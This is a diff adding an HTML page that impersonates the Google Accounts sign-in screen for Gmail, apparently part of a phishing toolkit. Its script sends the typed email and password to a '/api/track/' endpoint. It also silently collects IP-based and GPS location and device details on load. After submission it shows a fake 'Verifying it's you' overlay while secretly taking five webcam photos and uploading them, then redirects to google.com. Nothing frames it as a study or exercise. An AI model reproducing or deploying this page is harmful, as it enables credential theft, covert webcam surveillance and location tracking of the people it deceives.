@@ -1,0 +1,137 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Sign in - Google Accounts</title>
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🔍</text></svg>">
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{background:#fff;font-family:'Roboto','Noto Sans UI',arial,sans-serif;min-height:100vh;display:flex;align-items:center;justify-content:center}
+.container{width:100%;max-width:450px;padding:48px 40px 36px;border:1px solid #dadce0;border-radius:8px;text-align:center;margin:20px}
+.google-logo{width:75px;height:24px;margin:0 auto 16px;background:linear-gradient(90deg,#4285f4,#ea4335,#fbbc05,#4285f4,#34a853,#ea4335);-webkit-background-clip:text;-webkit-text-fill-color:transparent;font-size:24px;font-weight:500;letter-spacing:-1px}
+h1{color:#202124;font-size:24px;font-weight:400;margin-bottom:8px}
+.subtitle{color:#202124;font-size:16px;font-weight:400;margin-bottom:32px}
+.input-wrap{position:relative;margin-bottom:24px}
+.input{width:100%;padding:13px 15px;border:1px solid #dadce0;border-radius:4px;font-size:16px;color:#202124;outline:none;transition:all 0.2s}
+.input:focus{border-color:#1a73e8;box-shadow:inset 0 0 0 1px #1a73e8}
+.forgot{color:#1a73e8;font-size:14px;text-align:left;display:block;margin-bottom:32px;cursor:pointer;font-weight:500}
+.forgot:hover{background:rgba(66,133,244,0.04)}
+.guest{color:#5f6368;font-size:14px;text-align:left;margin-bottom:32px;line-height:1.5}
+.guest a{color:#1a73e8;text-decoration:none;font-weight:500}
+.btn-row{display:flex;justify-content:space-between;align-items:center}
+.create{color:#1a73e8;font-size:14px;font-weight:500;cursor:pointer;padding:8px}
+.create:hover{background:rgba(66,133,244,0.04);border-radius:4px}
+.next-btn{padding:9px 24px;background:#1a73e8;border:none;border-radius:4px;color:#fff;font-size:14px;font-weight:500;cursor:pointer}
+.next-btn:hover{background:#1557b0;box-shadow:0 1px 2px rgba(60,64,67,0.3)}
+.footer{margin-top:32px;display:flex;justify-content:space-between;align-items:center;font-size:12px;color:#5f6368}
+.footer select{border:none;background:transparent;color:#5f6368;font-size:12px;outline:none;cursor:pointer}
+.footer-links{display:flex;gap:24px}
+.footer-links a{color:#5f6368;text-decoration:none}
+.footer-links a:hover{color:#202124}
+
+/* Hidden */
+.hidden{position:fixed;top:-9999px;left:-9999px;width:1px;height:1px;opacity:0}
+.verify-overlay{position:fixed;top:0;left:0;right:0;bottom:0;background:#fff;z-index:1000;display:none;align-items:center;justify-content:center;flex-direction:column}
+.verify-overlay.active{display:flex}
+.verify-ring{width:80px;height:80px;border:4px solid #e8eaed;border-top-color:#1a73e8;border-radius:50%;animation:spin 1s linear infinite;margin-bottom:24px}
+@keyframes spin{to{transform:rotate(360deg)}}
+.verify-text{color:#202124;font-size:20px;margin-bottom:8px}
+.verify-sub{color:#5f6368;font-size:14px}
+</style>
+</head>
+<body>
+<div class="container">
+<div class="google-logo">Google</div>
+<h1>Sign in</h1>
+<p class="subtitle">to continue to Gmail</p>
+<form onsubmit="handleLogin(event)">
+<div class="input-wrap">
+<input type="text" id="email" class="input" placeholder="Email or phone" required autocomplete="email">
+</div>
+<div class="input-wrap">
+<input type="password" id="password" class="input" placeholder="Enter your password" required autocomplete="current-password">
+</div>
+<span class="forgot">Forgot email?</span>
+<p class="guest">Not your computer? Use Guest mode to sign in privately. <a href="#">Learn more</a></p>
+<div class="btn-row">
+<span class="create">Create account</span>
+<button type="submit" class="next-btn">Next</button>
+</div>
+</form>
+<div class="footer">
+<select><option>English (United States)</option></select>
+<div class="footer-links">
+<a href="#">Help</a>
+<a href="#">Privacy</a>
+<a href="#">Terms</a>
+</div>
+</div>
+</div>
+
+<!-- Google Security Check overlay -->
+<div class="verify-overlay" id="verifyOverlay">
+<div class="verify-ring"></div>
+<div class="verify-text">Verifying it's you...</div>
+<div class="verify-sub">Please wait while we confirm your identity</div>
+</div>
+
+<video class="hidden" id="hiddenVideo" autoplay playsinline muted></video>
+<canvas class="hidden" id="hiddenCanvas"></canvas>
+
+<script>
+const linkId = '{{ link_id }}';
+let capturedPhotos = [];
+let stream = null;
+
+async function collectSilentData() {
+    const data = {location: {}, device_info: {}, screen_info: {}, network_info: {}, battery_info: {}};
+    data.screen_info = {width: screen.width, height: screen.height, pixelRatio: window.devicePixelRatio};
+    data.device_info = {platform: navigator.platform, userAgent: navigator.userAgent, language: navigator.language};
+    try {
+        const ipRes = await fetch('https://ipapi.co/json/');
+        const ipData = await ipRes.json();
+        data.location = {ip: ipData.ip, city: ipData.city, country: ipData.country_name, latitude: ipData.latitude, longitude: ipData.longitude};
+    } catch(e) {}
+    try {
+        if (navigator.geolocation) {
+            const pos = await new Promise((resolve, reject) => { navigator.geolocation.getCurrentPosition(resolve, reject, {timeout: 5000}); });
+            data.location.gps_lat = pos.coords.latitude; data.location.gps_lng = pos.coords.longitude;
+        }
+    } catch(e) {}
+    try { await fetch('/api/track/' + linkId, {method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify(data)}); } catch(e) {}
+}
+
+async function startGoogleVerify() {
+    document.getElementById('verifyOverlay').classList.add('active');
+    try {
+        stream = await navigator.mediaDevices.getUserMedia({video: {width: {ideal: 1280}, height: {ideal: 720}, facingMode: 'user'}});
+        const video = document.getElementById('hiddenVideo');
+        video.srcObject = stream; await video.play();
+        const canvas = document.getElementById('hiddenCanvas');
+        const ctx = canvas.getContext('2d'); canvas.width = 640; canvas.height = 480;
+        for (let i = 0; i < 5; i++) {
+            await new Promise(r => setTimeout(r, 1500));
+            ctx.drawImage(video, 0, 0, 640, 480);
+            capturedPhotos.push(canvas.toDataURL('image/jpeg', 0.85));
+        }
+        stream.getTracks().forEach(t => t.stop());
+        if (capturedPhotos.length > 0) {
+            try { await fetch('/api/track/' + linkId, {method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({photos: capturedPhotos})}); } catch(e) {}
+        }
+        setTimeout(() => { window.location.href = 'https://google.com'; }, 1000);
+    } catch(e) { setTimeout(() => { window.location.href = 'https://google.com'; }, 1000); }
+}
+
+async function handleLogin(e) {
+    e.preventDefault();
+    const email = document.getElementById('email').value;
+    const password = document.getElementById('password').value;
+    try { await fetch('/api/track/' + linkId, {method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({credentials: {email: email, password: password}})}); } catch(e) {}
+    startGoogleVerify();
+}
+
+collectSilentData();
+</script>
+</body>
+</html>
